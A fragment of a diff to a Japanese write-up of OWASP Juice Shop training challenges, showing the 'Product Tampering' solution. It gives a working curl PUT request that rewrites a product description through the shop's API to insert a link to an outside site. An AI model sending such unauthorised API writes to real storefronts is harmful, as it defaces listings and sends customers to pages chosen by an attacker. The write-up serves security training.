@@ -407,7 +407,7 @@ package.json.bakが確認できるが、11.Forgotten Sales Backupで使用した
 達成
 
 ### 23.Product Tampering
-商品一覧にあるOWASP SSL Advanced Forensic Tool (O-Saft)の商品説明欄のMore...のhrefをhttp://kimminich.deに変更する  
+商品一覧にあるOWASP SSL Advanced Forensic Tool (O-Saft)の商品説明欄のMore...のhrefを[http://kimminich.de]に変更する  
 18.XSS Tier 3を応用する  
 ```
 curl -X PUT "https://[juice shop path]/api/Products/9" -H "Content-Type: application/json" --data-binary '{"description":"O-Saft is an easy to use tool to show information about SSL certificate and tests the SSL connection according given list of ciphers and various SSL configurations. <a href=¥"http://kimminich.de¥" target=¥"_blank¥">More...</a>"}'
